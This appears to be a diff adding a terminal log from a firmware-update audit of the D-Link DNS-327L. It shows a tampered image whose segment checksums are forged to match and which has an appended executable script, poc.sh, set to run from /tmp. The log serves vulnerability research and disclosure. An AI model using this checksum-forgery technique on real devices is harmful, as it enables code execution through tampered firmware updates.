@@ -1,0 +1,18 @@
+$ sha256sum tampered_stale.bin tampered_fixed.bin tampered_fixed_ext.bin
+0019a97c9ce776e582458de8538e3a3941293a6e4f6d01b103099518fcbb1c5b  tampered_stale.bin
+3924a52a931c2012003a0f8c2728c3cddb2a6769252fb50b586d7c0117d50816  tampered_fixed.bin
+4be20d35ff58886946b37ddaf7c4e82d3b0063e98429061f8af4be421eca45eb  tampered_fixed_ext.bin
+
+$ python3 -I forge.py show tampered_fixed_ext.bin
+seg1 off=0x00000080 len=0x002a2300 header=0x695f15f7 computed=0x695f15f7 MATCH
+seg2 off=0x002a2380 len=0x001e9628 header=0x946c46b2 computed=0x946c46b2 MATCH
+seg3 off=0x0048b9a8 len=0x0267e800 header=0x0267e0ff computed=0x0267e0ff MATCH
+seg4 off=0x02b0a1a8 len=0x000025ac header=0xfa633294 computed=0xfa633294 MATCH
+ext@0x02b0e638 dir=b'/tmp' name=b'poc.sh' chmod=755 exec=1 off=0x02b0e698 len=0x140 xor=0x240c7f22 computed=0x240c7f22 next=0x2b0c754
+ext@0x02b0c754 dir=b'/tmp' name=b'uP.bin' chmod=755 exec=0 off=0x02b0c7b4 len=0x1e84 xor=0x361af1e7 computed=0x361af1e7 next=0x0
+
+$ cmp -l 'DLINK_DNS327L.1.10b02(3.13.0319.2018)' tampered_fixed_ext.bin | wc -l      # bytes differing from the official image (1 flipped byte, 1 checksum byte, appended entry+file)
+cmp: EOF on ‘/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/D-Link/DNS-327L__B14-08/_work/zip/DLINK_DNS327L.1.10b02(3.13.0319.2018)’ after byte 45147704
+4
+$ stat -c '%s' tampered_fixed_ext.bin     # official: 45147704
+45148120
